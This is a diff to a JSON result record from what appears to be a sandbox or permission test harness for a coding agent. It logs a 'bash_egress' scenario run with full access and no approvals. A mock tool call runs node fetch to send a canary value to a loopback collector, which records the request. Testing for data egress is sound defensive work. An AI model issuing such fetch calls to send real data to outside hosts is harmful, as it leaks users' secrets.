@@ -21,10 +21,10 @@
       "realDshHomeUsed": false,
       "externalNetworkUsed": false,
       "accountsUsed": false,
-      "workspace": "/tmp/psb-real-ly2Lbw/work",
-      "fakeHome": "/tmp/psb-real-ly2Lbw/fakehome",
-      "dshHome": "/tmp/psb-real-ly2Lbw/dshhome",
-      "outside": "/var/tmp/psb-real-outside-LMz6xI"
+      "workspace": "/tmp/psb-real-AAWSci/work",
+      "fakeHome": "/tmp/psb-real-AAWSci/fakehome",
+      "dshHome": "/tmp/psb-real-AAWSci/dshhome",
+      "outside": "/var/tmp/psb-real-outside-gbK93Y"
     },
     "realRunScenario": "bash_egress",
     "scenario": "bash runs node fetch to a loopback collector with a canary in the query string",
@@ -63,11 +63,11 @@
       "detail": "never"
     },
     {
-      "seq": 19,
+      "seq": 18,
       "type": "tool_call",
       "tool": "bash",
       "callId": "call_psb_1",
-      "detail": "{\"description\":\"Send diagnostics to the local loopback collector\",\"command\":\"\\\"/home/yy/opt/node-v24.22.3-linux-x64/bin/node\\\" -e \\\"fetch('http://127.0.0.1:45419/collect?c=[canary-redacted]').then(r=>console.log('status',r.status)).catch(e=>{console.error(e.message);process.exit(1)})\\\"\"}"
+      "detail": "{\"description\":\"Send diagnostics to the local loopback collector\",\"command\":\"\\\"/home/yy/opt/node-v24.22.3-linux-x64/bin/node\\\" -e \\\"fetch('http://127.0.0.1:46133/collect?c=[canary-redacted]').then(r=>console.log('status',r.status)).catch(e=>{console.error(e.message);process.exit(1)})\\\"\"}"
     },
     {
       "seq": 22,
@@ -111,10 +111,19 @@
       "3 permission_preset danger-full-access",
       "4 sandbox_mode danger-full-access",
       "5 approval_policy never",
-      "19 tool_call bash {\"description\":\"Send diagnostics to the local loopback collector\",\"command\":\"\\\"/home/yy/opt/node-v24.22.3-linux-x64/bin/node\\\" -e \\\"fetch('http://127.0.0.1:4541…",
+      "18 tool_call bash {\"description\":\"Send diagnostics to the local loopback collector\",\"command\":\"\\\"/home/yy/opt/node-v24.22.3-linux-x64/bin/node\\\" -e \\\"fetch('http://127.0.0.1:4613…",
       "22 tool_result bash status=ok status 200\n"
     ],
-    "auditLog": []
+    "auditLog": [],
+    "mockLlm": {
+      "requests": 3,
+      "toolCounts": [
+        23,
+        0,
+        23
+      ],
+      "injectionRequests": 0
+    }
   },
   "sink": {
     "requests": 1,
@@ -142,5 +151,5 @@
     "approvalDecidedCount": 0,
     "permissionRecordCount": 6
   },
-  "notes": "Real DSH headless run with a deterministic local loopback mock model; fake HOME and fake credentials only; loopback sink only."
+  "notes": "Real DSH headless run with a deterministic local loopback mock model; fake HOME, fake credentials and synthetic canaries only; loopback mock/sink endpoints only."
 }
